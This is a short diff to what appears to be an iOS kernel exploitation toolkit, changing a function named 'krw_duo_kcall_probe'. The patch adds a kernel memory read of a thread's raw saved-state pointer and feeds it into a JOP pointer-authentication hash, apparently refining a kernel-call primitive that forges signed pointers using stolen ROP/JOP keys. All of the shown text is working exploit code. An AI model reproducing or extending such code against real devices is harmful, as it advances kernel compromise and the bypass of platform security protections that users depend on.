@@ -13436,7 +13436,7 @@ BOOL krw_duo_kcall_probe(int mode, krw_log_block_t logger, NSError **error) {
     mach_port_t exceptionPort = MACH_PORT_NULL;
     uint64_t selfProc = 0, selfProcRO = 0, selfTask = 0;
     uint64_t selfMap = 0, selfPmap = 0;
-    uint64_t kernelThread = 0, savedStateAddress = 0;
+    uint64_t kernelThread = 0, savedStateAddress = 0, savedStateRaw = 0;
     uint64_t targetRopKey = 0, targetJopKey = 0;
     uint64_t savedX16 = 0, savedX17 = 0, savedJopHash = 0;
     uint64_t pageBase = 0, pageSize = 0;
@@ -13572,6 +13572,11 @@ BOOL krw_duo_kcall_probe(int mode, krw_log_block_t logger, NSError **error) {
                                 @"kcall ARM_SAVED_STATE64")) {
         goto cleanup;
     }
+    if (!RCRead64(kernelThread + o->thread_machine_user_state,
+                  &savedStateRaw, &opErr,
+                  @"kcall raw saved-state pointer")) {
+        goto cleanup;
+    }
     if (!RCRead(savedStateAddress, savedCtx, sizeof(savedCtx), &opErr,
                 @"kcall full saved context")) {
         goto cleanup;
@@ -13602,7 +13607,7 @@ BOOL krw_duo_kcall_probe(int mode, krw_log_block_t logger, NSError **error) {
         goto cleanup;
     }
     RCDuoJOPHashInputs originalInputs = {
-        .savedState = savedStateAddress,
+        .savedState = savedStateRaw ? savedStateRaw : savedStateAddress,
         .pc = savedTail.pc,
         .cpsr = savedTail.cpsr,
         .lr = savedTail.lr,
